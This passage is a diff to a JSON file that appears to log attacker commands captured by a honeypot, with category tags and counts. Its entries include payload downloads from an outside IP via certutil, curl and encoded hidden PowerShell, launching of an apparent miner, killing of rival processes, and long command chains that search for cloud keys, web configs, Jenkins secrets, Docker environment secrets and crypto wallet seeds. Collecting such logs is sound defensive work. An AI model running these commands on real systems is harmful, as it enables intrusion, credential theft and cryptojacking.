+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w23290.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
     },
     {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w245fd.cmd\"",
@@ -79267,6 +79294,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 9404 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-29",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 9588 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 2,
@@ -79681,6 +79717,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /f /im w66394.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im w6a8c1.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 2,
@@ -79839,6 +79884,15 @@
       "times_seen": 2,
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im w9470f.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
@@ -80878,15 +80932,6 @@
       "answered_by": "llm"
     },
     {
-      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w23290.cmd\"",
-      "category": "execution",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-30",
-      "last_seen": "2026-12-30",
-      "answered_by": "canned"
-    },
-    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w23de8.cmd\"",
       "category": "execution",
       "times_seen": 1,
@@ -81346,6 +81391,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w514fd.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w53182.cmd\"",
       "category": "execution",
       "times_seen": 1,
@@ -81496,6 +81550,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w69076.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -81892,6 +81955,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w9d8fd.cmd\"",
+      "category": "execution",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -86269,6 +86341,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "C:\\Windows\\Temp\\m855f76aa.exe nopause",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "C:\\Windows\\Temp\\m85d19eaa.exe nopause",
       "category": "other",
       "times_seen": 1,
@@ -86950,6 +87031,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w14f9b.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -87907,6 +87997,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w514fd.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w53182.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
       "category": "other",
       "times_seen": 1,
@@ -88165,6 +88264,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w69076.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -88786,6 +88894,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "cd /d \"%TEMP%\" \u0026 start \"\" /b \"%TEMP%\\w9d8fd.exe\" -c \"%TEMP%\\c2.json\" --log-file \"%TEMP%\\m.log\" --threads=%NUMBER_OF_PROCESSORS%",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -90496,6 +90613,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "certutil -urlcache -split -f http://45.7.29.24/images/SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -96616,6 +96742,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
+      "command": "curl.exe -s -L -o C:\\Windows\\Temp\\SyncHost.exe http://45.7.29.24/images/SyncHost.exe",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -107194,6 +107329,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo http://45.7.29.24/images/abc.txt \u003e C:\\Windows\\Temp\\sources.txt",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo hwIABm2M+QAAAhEXb5ECAAYocwAACt4mJnIZBQBwERdvhwIABoyYAAABERdvhwIABm2M+QAAAihyAAAK3gDeShEGKHUAAAosIQYHCREPEQURCBEEEQ4XEQkRBxETEQ0REBERKKwAAAYmKgYHEQYIEQ8RBREIEQQRDhcRCxEHEQwREBERKK8AAAYmKioBKAAAAADZAxTtAxsUAAABAAAgBSxMBSYUAAABAAD7BB4ZBVsXAAA",
       "category": "other",
       "times_seen": 1,
@@ -114277,6 +114421,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7ACQAbwA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAXABTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcAA6AC8ALwA0ADUALgA3AC4AMgA5AC4AMgA0AC8AaQBtAGEAZwBlAHMALwBTAHkAbgBjAEgAbwBzAHQALgBlAHgAZQAnACwAJABvACkAfQBjAGEAdABjAGgAewAgAHQAcgB5AHsAIAAk",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIAAxADIAMgA4ADgAKQB9AGMAYQB0AGMAaAB7AH0AOwAkAG8APQAnAEMAOgBcAFcAaQBuAGQAbwB3AHMAXABUAGUAbQBwAFwAXwBkAGwALgB0AG0AcAAnADsAdAByAHkAewAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACcAaAB0AHQAcABzADoALwAvADQAOQAuADIANAA5AC4AMQA5ADUALgA1ADEALwBpAG0AYQBnAGUAcwAvAFMAeQBuAGMASABvAHMAdAAuAGUAeABlACcALAAkAG8AKQB9AGMAYQB0AGMAaAB7ACAAdAByAHkAewAgACQA",
       "category": "other",
       "times_seen": 1,
@@ -118192,6 +118345,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 12184 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 12204 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -118405,6 +118567,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 4832 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -118675,6 +118846,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 5952 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -119524,6 +119704,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 8652 /PID 8960 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 8696 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -119746,15 +119935,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "taskkill /F /PID 9404 \u003enul 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-29",
-      "last_seen": "2026-12-29",
       "answered_by": "canned"
     },
     {
@@ -120226,6 +120406,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /f /im w14f9b.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im w157ed.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -120358,6 +120547,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im w23290.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -120919,15 +121117,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "taskkill /f /im w66394.exe \u003enul 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-30",
-      "last_seen": "2026-12-30",
-      "answered_by": "canned"
-    },
-    {
       "command": "taskkill /f /im w67a8b.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -121090,6 +121279,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /f /im w7f245.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im w828ae.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -121159,15 +121357,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
-      "answered_by": "canned"
-    },
-    {
-      "command": "taskkill /f /im w9470f.exe \u003enul 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-30",
-      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -121657,6 +121846,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /f /im wd350b.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im wd37d6.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -121825,6 +122023,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im wf8077.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -124024,6 +124231,762 @@
       "answered_by": "canned"
     },
     {
+      "command": "whoami\u0026echo NXPOOL:00844171\u0026echo ===NX:inetpub=== \u0026 type \"C:\\inetpub\\wwwroot\\web.config\" 2\u003enul \u0026 dir /s /b C:\\inetpub\\*.config C:\\inetpub\\*.json 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:0214481d\u0026echo ===NX:seeds=== \u0026 for /d %u in (C:\\Users\\*) do @dir /s /b \"%u\\Desktop\\seed*\" \"%u\\Desktop\\mnemonic*\" \"%u\\Desktop\\recovery*\" \"%u\\Desktop\\backup*\" \"%u\\Desktop\\wallet*\" \"%u\\Documents\\seed*\" \"%u\\Documents\\mnemonic*\" \"%u\\Documents\\recovery*\" \"%u\\Documents\\wallet*backup*\" \"%u\\Downloads\\seed*\" \"%u\\Downloads\\mnemonic*\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:04292ef3\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"$ANSIBLE_VAULT\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:05c92000\u0026echo ===NX:userdist=== \u0026 type \"%APPDATA%\\FileZilla\\recentservers.xml\" 2\u003enul \u0026 type \"%APPDATA%\\FileZilla\\sitemanager.xml\" 2\u003enul \u0026 dir /s /b \"%APPDATA%\\Bitcoin\\wallet.dat\" \"%APPDATA%\\Electrum\\wallets\\*\" \"%APPDATA%\\Ethereum\\keystore\\*\" \"%USERPROFILE%\\.aws\\credentials\" \"%USERPROFILE%\\.aws\\config\" \"%USERPROFILE%\\.git-credentials\" \"%USERPROFILE%\\.netrc\" \"%USERPROFILE%\\.s3cfg\" \"%APPDATA%\\FileZilla\\*\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:06487fba\u0026echo ===NX:applicationHost=== \u0026 type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:07684409\u0026for /d %u in (C:\\Users\\*) do @for /r \"%u\" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:0c5fc16e\u0026for %d in (\"C:\\Program Files\\Jenkins\" \"C:\\ProgramData\\Jenkins\\.jenkins\" \"C:\\Jenkins\") do @(if exist \"%~d\\credentials.xml\" (echo ===NX:%~d\\credentials.xml=== \u0026 type \"%~d\\credentials.xml\" \u0026 echo.) \u0026 if exist \"%~d\\secrets\\master.key\" (echo ===NX:%~d\\secrets\\master.key=== \u0026 type \"%~d\\secrets\\master.key\" \u0026 echo.) \u0026 if exist \"%~d\\secrets\\hudson.util.Secret\" (echo ===NX:%~d\\secrets\\hudson.util.Secret=[redacted] \u0026 certutil -encode -f \"%~d\\secrets\\hudson.util.Secret\" - \u0026 echo.))",
+      "category": "download",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:0e92f9e7\u0026for /r \"%CD%\" %f in (wp-config.php .env database.php mail.php services.php env.php auth.json settings.php configuration.php) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:13f8e749\u0026for /f %i in ('docker ps -q 2^\u003enul') do @(echo ===NX:docker/%i=== \u0026 docker inspect --format \"{{range .Config.Env}}{{println .}}{{end}}\" %i 2\u003enul | findstr /i \"key token secret pass pwd credential auth private user host url dsn database db_ mysql postgres mongo redis amqp rabbit jdbc smtp mail aws azure gcp openai anthropic claude gemini kimi moonshot vercel api twilio stripe github gitlab slack discord supabase firebase cloudflare digitalocean shopify paypal telegram jwt session",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:16c126b9\u0026echo ===NX:userdist=== \u0026 type \"%APPDATA%\\FileZilla\\recentservers.xml\" 2\u003enul \u0026 type \"%APPDATA%\\FileZilla\\sitemanager.xml\" 2\u003enul \u0026 dir /s /b \"%APPDATA%\\Bitcoin\\wallet.dat\" \"%APPDATA%\\Electrum\\wallets\\*\" \"%APPDATA%\\Ethereum\\keystore\\*\" \"%USERPROFILE%\\.aws\\credentials\" \"%USERPROFILE%\\.aws\\config\" \"%USERPROFILE%\\.git-credentials\" \"%USERPROFILE%\\.netrc\" \"%USERPROFILE%\\.s3cfg\" \"%APPDATA%\\FileZilla\\*\" 2\u003enul",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:17e3dec4\u0026for /r \"%CD%\" %f in (.gitlab-ci.yml Jenkinsfile credentials.xml terraform.tfvars) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:1a51005f\u0026echo ===NX:machine.config=== \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config\" 2\u003enul \u0026 type \"C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config\" 2\u003enul",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:1fd015c0\u0026for /d %u in (C:\\Users\\*) do @for %f in (\"%u\\.vault_pass\" \"%u\\.vault_pass.txt\" \"%u\\vault_pass.txt\" \"%u\\vault_password.txt\") do @if exist %f (echo ===NX:%f=== \u0026 type %f \u0026 echo.)",
+      "category": "discovery",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:2ee47b00\u0026for /r \"%CD%\" %f in (settings.py database.yml secrets.yml credentials.yml.enc master.key package.json .npmrc) do @if exist \"%f\" (echo ===NX:%f=== \u0026 type \"%f\" \u0026 echo.)",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami\u0026echo NXPOOL:313bbad1\u0026for /f \"delims=\" %f in ('findstr /s /i /m /c:\"AKIA\" /c:\"ASIA\" /c:\"AWS_ACCESS_KEY_ID\" /c:\"AWS_SECRET_ACCESS_KEY\" /c:\"AWS_SESSION_TOKEN\" *.env \"C:\\Users\\*.env\" \"C:\\inetpub\\*.env\" *.ini \"C:\\Users\\*.ini\" \"C:\\inetpub\\*.ini\" *.json \"C:\\Users\\*.json\" \"C:\\inetpub\\*.json\" *.yml \"C:\\Users\\*.yml\" \"C:\\inetpub\\*.yml\" *.yaml \"C:\\Users\\*.yaml\" \"C:\\inetpub\\*.yaml\" *.config \"C:\\Users\\*.config\" \"C:\\inetpub\\*.config\" *.php \"C:\\Users\\*.php\" \"C:\\inetpub\\*.php\" *.py \"C:\\Users\\*.py\" \"C:\\inetpub\\*.py\" *.js \"C:\\Users\\*.js\" \"C:\\inetpub\\*.js\" *.ts \"C:\\Users\\*.ts\" \"C:\\inetpub\\*.ts\" *.txt \"C:\\Users\\*.txt\" \"C:\\inetpub\\*.txt\" *.xml \"C:\\Users\\*.xml\" \"C:\\inetpub\\*.xml\" *.properties \"C:\\Users\\*.properties\" \"C:\\inetpub\\*.properties\" *.tfvars \"C:\\Users\\*.tfvars\" \"C:\\inetpub\\*.tfvars\" *.cfg \"C:\\Users\\*.cfg\" \"C:\\inetpub\\*.cfg\" 2^\u003enul') do @(echo ===NX:%f=== \u0026 type \"%f\" \u0026",
+      "category": "credential access",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
